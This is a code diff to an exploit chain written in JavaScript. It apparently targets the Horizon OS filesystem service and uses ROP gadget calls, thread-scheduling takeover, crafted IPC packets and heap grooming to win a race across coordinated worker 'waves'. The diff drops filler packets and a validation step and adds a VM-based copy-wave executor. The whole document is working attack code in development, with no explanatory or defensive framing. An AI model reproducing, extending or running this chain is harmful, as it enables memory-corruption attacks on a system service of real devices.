@@ -1,12 +1,11 @@
 import coreRuntime from "../runtime.mjs";
-import {validateGuardPlan} from "../config.mjs";
 import {isVerboseLogging, verboseLog} from "../logger.mjs";
 import {formatOpenFootprint} from "../log-format.mjs";
+import {createVmCopyWaveExecutor} from "../helpers/wave-vm.mjs";
 
 const {
     F_Tick,
     GADGET_MEMCPY,
-    GADGET_MEMSET,
     allocPage,
     allocWorkerResources,
     applyCmifContext,
@@ -47,7 +46,7 @@ const {
 
 /**
  * S1: take control of how the raw threads the exploit already owns get
- * scheduled. The worker priorities need 13 contiguous slots under Horizon's limit.
+ * scheduled. The worker priorities need 10 contiguous slots under Horizon's limit.
  */
 export async function borrowRawThreadScheduling() {
     const rawScheduling = borrowThreadScheduling();
@@ -64,9 +63,9 @@ export async function borrowRawThreadScheduling() {
         return failedStep("svc-set-core-mask-not-found");
     }
 
-    if (rawScheduling.priority + 12 > 63) {
+    if (rawScheduling.priority + 9 > 63) {
         return failedStep("priority-range-too-narrow",
-                          "base=" + rawScheduling.priority + "; need=13");
+                          "base=" + rawScheduling.priority + "; need=10");
     }
 
     return {ok: true, rawScheduling};
@@ -79,10 +78,13 @@ export async function borrowRawThreadScheduling() {
  */
 export async function openFspSessions({helpers}) {
     const handles = {
+        absorberHandle: 0,
         auxiliaryStorageHandle: 0,
         candidateHandle: 0,
         extentTriggerHandle: 0,
+        extraAbsorberHandles: [],
         extraStorages: [],
+        originalCandidateHandle: 0,
         pinHandle: 0,
         rootClones: [],
         saveClones: [],
@@ -471,18 +473,15 @@ export async function openStorageAndClones({
 
         saveClones.push(handle);
     }
-    for (let i = 0; i < 4; i++) {
-        const handle = cloneFsSession(rootSession);
+    const rootClone = cloneFsSession(rootSession);
 
-        if (!handle) {
-            removeScratchTree(savedHandle, SCRATCH_DIR);
-            cleanupHandles();
-            return failedStep("root-filesystem-clone-failed",
-                              "index=" + i);
-        }
-
-        rootClones.push(handle);
+    if (!rootClone) {
+        removeScratchTree(savedHandle, SCRATCH_DIR);
+        cleanupHandles();
+        return failedStep("root-filesystem-clone-failed", "index=0");
     }
+
+    rootClones.push(rootClone);
 
     return {ok: true, rootClones, saveClones, storageHandle};
 }
@@ -522,11 +521,7 @@ export function allocatePacketBuffers({
     canaryPath
 }) {
     const triggerBuf = allocPage(0x2000);
-    const fragmentBufs = [];
-
-    for (let i = 0; i < 4; i++) {
-        fragmentBufs.push(allocPage(0x2000));
-    }
+    const fragmentBufs = [allocPage(0x2000)];
 
     const canaryBufMem = allocPage(0x1000);
     writeStr(canaryBufMem, canaryPath);
@@ -538,28 +533,18 @@ export function allocatePacketBuffers({
     writeStr(guardBuf0, guardPath);
     writeStr(guardBuf1, guardPathC);
 
-    const fillerSrc = "/NS2_SRC00000000";
-    const fillerDst = normalizedPath(SCRATCH_DIR + "/page_absent", 0x7EF);
-    const fillerBuf0 = allocPage(0x1000);
-    const fillerBuf1 = allocPage(0x1000);
-    writeStr(fillerBuf0, fillerSrc);
-    writeStr(fillerBuf1, fillerDst);
-
-    return {ok: true, canaryBufMem, fillerBuf0, fillerBuf1,
-        fillerDst, fillerSrc, fragmentBufs, guardBuf0, guardBuf1, guardPath,
+    return {ok: true, canaryBufMem, fragmentBufs, guardBuf0, guardBuf1, guardPath,
         guardPathC, triggerBuf};
 }
 
 /**
- * S7: build the 13 role packets. A packet's index in `REQ` is its worker slot,
- * so each one is written in place instead of through a loop.
+ * S7: build one packet per launched role. A packet's index in `REQ` is its worker slot,
+ * so each one is written in place; the three unused slots stay empty.
  */
 export function buildIpcRequests({
     config,
     canaryBufMem,
     canaryPath,
-    fillerBuf0,
-    fillerBuf1,
     fragmentBufs,
     guardBuf0,
     guardBuf1,
@@ -567,28 +552,11 @@ export function buildIpcRequests({
 }) {
     const REQ = [];
 
-    /*
-     * The guard list is a config claim, so it is checked before a single packet is written:
-     * a guard outside the rename slots would lose its own packet, and a delay list of the
-     * wrong length would leave a guard with no sleep to wait on.
-     */
-    const guardPlan = validateGuardPlan({
-        guardRoles: config.GUARD_ROLES,
-        guardDelays: config.guardDelays,
-        workerRoles: config.workerRoles,
-        candidateReadInWave: config.CANDIDATE_READ_IN_WAVE,
-        candidateReadRole: config.CANDIDATE_READ_ROLE,
-        fragmentRoles: config.FRAGMENT_ROLES
-    });
-
-    if (!guardPlan.ok) {
-        return {ok: false, error: guardPlan.error};
-    }
-
     const guardRoles = config.GUARD_ROLES;
+    const activeRoles = config.workerRoles.slice().sort((a, b) => a - b);
 
-    for (let i = 0; i < 13; i++) {
-        REQ.push(allocPage(0x2000));
+    for (const role of activeRoles) {
+        REQ[role] = allocPage(0x2000);
     }
 
     // Role 0: Commit (cmd 10)
@@ -598,49 +566,14 @@ export function buildIpcRequests({
     const bottleneckRecv = allocPage(config.WAVE_READ_SIZE + 0x2000);
     prepareIpcStorageReadPacket(REQ[1], 0, config.WAVE_READ_SIZE, bottleneckRecv);
 
-    // Roles 2-5: fragment cmd 1002
-    for (let i = 0; i < 4; i++) {
-        prepPacket(REQ[2 + i], (4 | (1 << 16)) >>> 0, 8,
-                   [[16, 0x49434653], [24, 1002]]);
-        writeXDesc(REQ[2 + i], 8, fragmentBufs[i], config.SLOT_SIZE);
-    }
+    // Role 2: the one path fragment (cmd 1002)
+    prepPacket(REQ[2], (4 | (1 << 16)) >>> 0, 8,
+               [[16, 0x49434653], [24, 1002]]);
+    writeXDesc(REQ[2], 8, fragmentBufs[0], config.SLOT_SIZE);
 
     // Role 6: canary GetEntryType (cmd 7)
     prepPacket(REQ[6], (4 | (1 << 16)) >>> 0, 8, [[16, 0x49434653], [24, 7]]);
     writeXDesc(REQ[6], 8, canaryBufMem, canaryPath.length + 1);
-
-    /*
-     * Rename slots. A guard carries two 0x300-byte paths, so the module allocates one class-42
-     * buffer per path and the role holds two 0x330 chunks for the length of its handler: that
-     * is the dose. A filler carries a short source and a 0x7F0 destination, which lands in
-     * class 0x800 and leaves the class-42 slab alone. GUARD_ROLES decides which slot gets
-     * which; the validation above already proved the list is inside these slots.
-     */
-    for (let idx = 7; idx <= 8; idx++) {
-        if (guardRoles.indexOf(idx) >= 0) {
-            continue;
-        }
-
-        prepPacket(REQ[idx], (4 | (2 << 16)) >>> 0, 8,
-                   [[32, 0x49434653], [40, 5]]);
-        writeXDesc(REQ[idx], 8, fillerBuf0, 16);
-        writeXDesc(REQ[idx], 16, fillerBuf1, 0x7F0, 1);
-    }
-
-    /*
-     * The candidate-read slot keeps its filler packet unless the in-wave read is armed, in
-     * which case it carries an IStorage::Read on the candidate instead. Only the packet
-     * changes here: the response buffer is allocated now, before any wave, so the send only
-     * has to patch the handle and the array allocation happens at the read, inside the wave.
-     */
-    let candidateReadBuf = 0;
-
-    if (config.CANDIDATE_READ_IN_WAVE === true) {
-        candidateReadBuf = allocPage(0x1000);
-        call_rop(GADGET_MEMSET, candidateReadBuf, 0xA5n, BigInt(config.CANDIDATE_READ_BYTES));
-        prepareIpcStorageReadPacket(REQ[config.CANDIDATE_READ_ROLE], 0,
-                                    config.CANDIDATE_READ_BYTES, candidateReadBuf);
-    }
 
     // Role 9 support packets: pin, clear, pre-release
     const pinPkt = allocPage(0x2000);
@@ -660,11 +593,13 @@ export function buildIpcRequests({
     write32(REQ[9] + 28n, 0n);
 
     // Guard RenameFile (cmd 5): every role in the dose, in list order.
+
     for (const role of guardRoles) {
         prepPacket(REQ[role], (4 | (2 << 16)) >>> 0, 8,
                    [[32, 0x49434653], [40, 5]]);
         writeXDesc(REQ[role], 8, guardBuf0, 0x301);
         writeXDesc(REQ[role], 16, guardBuf1, 0x301, 1);
+
     }
 
     // Role 12: trigger GetEntryType (cmd 7)
@@ -672,20 +607,17 @@ export function buildIpcRequests({
                [[16, 0x49434653], [24, 7]]);
     writeXDesc(REQ[12], 8, triggerBuf, config.SLOT_SIZE);
 
-    return {ok: true, REQ, candidateReadBuf, clearPkt, pinPkt, prePkt};
+    return {ok: true, REQ, clearPkt, pinPkt, prePkt};
 }
 
 /**
- * S8: prove that the filler and guard path pairs resolve as absent, then open
- * the auxiliary storage the alias copy uses.
+ * S8: prove that the guard path pair resolves as absent, then open the
+ * auxiliary storage the alias copy uses.
  */
 export async function checkPathPair({
-    config,
     helpers,
     handleResources,
     SCRATCH_DIR,
-    fillerDst,
-    fillerSrc,
     guardPath,
     guardPathC,
     pktBuf,
@@ -698,43 +630,13 @@ export async function checkPathPair({
         auxiliaryStorageHandle
     });
 
-    const fillersActive = config.workerRoles.includes(7) ||
-        config.workerRoles.includes(8);
-    let fillerControlOk = true;
+    const guardControl = await helpers.checkPathPairQuiet(guardPath, 0x301, guardPathC, 0x301,
+                                                          {savedHandle, returnDiagnostics: true});
 
-    if (fillersActive) {
-        const fillerControl = await helpers.checkPathPairQuiet(fillerSrc, 16, fillerDst, 0x7F0,
-                                                               {savedHandle, returnDiagnostics: true});
-        fillerControlOk = fillerControl.ok;
-    }
-
-    let guardControl = null;
-
-    if (fillerControlOk) {
-        guardControl = await helpers.checkPathPairQuiet(guardPath, 0x301, guardPathC, 0x301,
-                                                        {savedHandle, returnDiagnostics: true});
-    }
-
-    let guardControlOk = null;
-
-    if (guardControl) {
-        guardControlOk = guardControl.ok;
-    }
-
-    const controlOk = Boolean(fillerControlOk && guardControlOk);
-
-    if (!controlOk) {
+    if (!guardControl.ok) {
         removeScratchTree(savedHandle, SCRATCH_DIR);
         cleanupHandles();
-        let guardControlDetail = "not-run";
-
-        if (guardControlOk !== null) {
-            guardControlDetail = String(Boolean(guardControlOk));
-        }
-
-        return failedStep("path-pair-control-failed",
-                          "filler=" + Boolean(fillerControlOk) + "; guard=" +
-            guardControlDetail);
+        return failedStep("path-pair-control-failed", "guard=false");
     }
 
     const traceAuxiliary = isVerboseLogging();
@@ -766,10 +668,14 @@ export function applyCmifContexts({
     pinPkt,
     prePkt
 }) {
-    for (let roleIndex = 0; roleIndex < 13; roleIndex++) {
+    for (let roleIndex = 0; roleIndex < REQ.length; roleIndex++) {
+        if (!REQ[roleIndex]) {
+            continue;
+        }
+
         let contextId = 9;
 
-        if (roleIndex === 0 || (roleIndex >= 2 && roleIndex <= 5)) {
+        if (roleIndex === 0 || roleIndex === 2) {
             contextId = 3;
         }
 
@@ -777,6 +683,7 @@ export function applyCmifContexts({
             applyCmifContext(REQ[roleIndex], contextId);
         }
     }
+
     applyCmifContext(pinPkt, 9);
     applyCmifContext(clearPkt, 9);
     applyCmifContext(prePkt, 9);
@@ -801,44 +708,81 @@ export async function prepareWaveInfrastructure({
     triggerBuf,
     triggerHandle,
     config,
-    rootSession
+    rootSession,
+    scheduling
 }) {
-    const roleHandles = [
-        saveClones[0], storageHandle, rootClones[0], rootClones[1],
-        rootClones[2], rootClones[3], saveClones[1], saveClones[2],
-        saveClones[3], 0, saveClones[4], saveClones[5], triggerHandle
-    ];
-
-    /*
-     * A path slot lent to the dose sends its rename on a save clone instead of its root clone.
-     * The clones come after the six the wave already uses, in dose order, so the mapping is
-     * stable whatever the slot is.
-     */
-    let borrowClone = 6;
-
-    for (const role of config.GUARD_ROLES || []) {
-        if (role < 2 || role > 5) {
-            continue;
-        }
-
-        roleHandles[role] = saveClones[borrowClone] || 0;
-        borrowClone++;
-    }
+    const prepStartedAt = Date.now();
+    const roleHandles = [];
+    roleHandles[0] = saveClones[0];
+    roleHandles[1] = storageHandle;
+    roleHandles[2] = rootClones[0];
+    roleHandles[6] = saveClones[1];
+    roleHandles[7] = saveClones[2];
+    roleHandles[8] = saveClones[3];
+    roleHandles[9] = 0;
+    roleHandles[10] = saveClones[4];
+    roleHandles[11] = saveClones[5];
+    roleHandles[12] = triggerHandle;
 
     const gates = createGateBlock();
 
     const plans = helpers.buildPlans({config: config, REQ, clearPkt,
         gates, pinPkt, prePkt, roleHandles,
         rootSession: rootSession, triggerBuf});
-    const sendIndices = plans.map(findLastSendIndex);
+    /* Array.from, not map: map skips the empty slots of the sparse plans array and leaves
+     * undefined holes instead of the -1 the wave analysis expects for an inactive role. */
+    const sendIndices = Array.from(plans, plan => plan ? findLastSendIndex(plan) : -1);
     const pinSendIndex = findSendForPacket(plans[9], pinPkt);
     const clearSendIndex = findSendForPacket(plans[9], clearPkt);
     const preSendIndex = findSendForPacket(plans[9], prePkt);
 
     const waveData = buildWaveFrames(plans, REQ, triggerBuf, sendIndices);
 
-    const workerResources = allocWorkerResources(13);
+    const workerResources = allocWorkerResources(config.workerRoles);
 
+    /*
+     * Install the VM copy wave now, before the pin and candidate phases: its frame, table and
+     * stack allocations belong to the payload's heap, but the resident-code scan and program
+     * build are too slow to run inside a copy window. The pool stays unlaunched until the copy
+     * phase, so the pin wave keeps its raw workers and its timing.
+     */
+    let vmCopyExecutor = null;
+
+    try {
+        vmCopyExecutor = createVmCopyWaveExecutor({
+            plans,
+            config,
+            gates,
+            scheduling,
+            waveData,
+            REQ
+        });
+    } catch (error) {
+        return failedStep("vm-copy-init-failed", String(error?.message || error));
+    }
+
+    if (isVerboseLogging()) {
+        await verboseLog("VM copy wave: " + vmCopyExecutor.layout.workerPlans.length +
+            " workers · roles=" + vmCopyExecutor.roles.join(",") +
+            " · slots=0x" + vmCopyExecutor.handleSlots.release.toString(16) +
+            "/0x" + vmCopyExecutor.handleSlots.trigger.toString(16) +
+            " · prep=" + (Date.now() - prepStartedAt) + " ms · layout=" +
+            vmCopyExecutor.buildMs.layout + " ms · workers=" +
+            vmCopyExecutor.buildMs.workers + " ms");
+
+        const install = vmCopyExecutor.buildMs.install;
+
+        await verboseLog("VM copy install: program=" + install.program +
+            " ms · state=" + install.state + " ms · code=" + install.code +
+            " ms · sizes=" + install.sizes + " ms · alloc=" + install.alloc +
+            " ms · compile=" + install.compile + " ms · frame=" + install.frame +
+            " ms · write=" + install.write + " ms");
+    }
+
+    /*
+     * Probe packet backups: role 9 restores each probe packet before sending it per copy, so
+     * the three packets keep their original bytes across waves.
+     */
     const pinBk = allocPage(0x2000);
     call_rop(GADGET_MEMCPY, pinBk, pinPkt, 0x1000n);
     const clearBk = allocPage(0x2000);
@@ -856,7 +800,8 @@ export async function prepareWaveInfrastructure({
         triggerFirstByte: 0x2F
     };
 
-    return {ok: true, clearSendIndex, gates, pinSendIndex, preSendIndex, roleHandles, sendIndices, waveData, waveExtra, workerResources};
+    return {ok: true, clearSendIndex, gates, pinSendIndex, preSendIndex,
+        roleHandles, sendIndices, vmCopyExecutor, waveData, waveExtra, workerResources};
 }
 
 /** Failure shape shared by the setup steps: a reason code plus optional detail. */
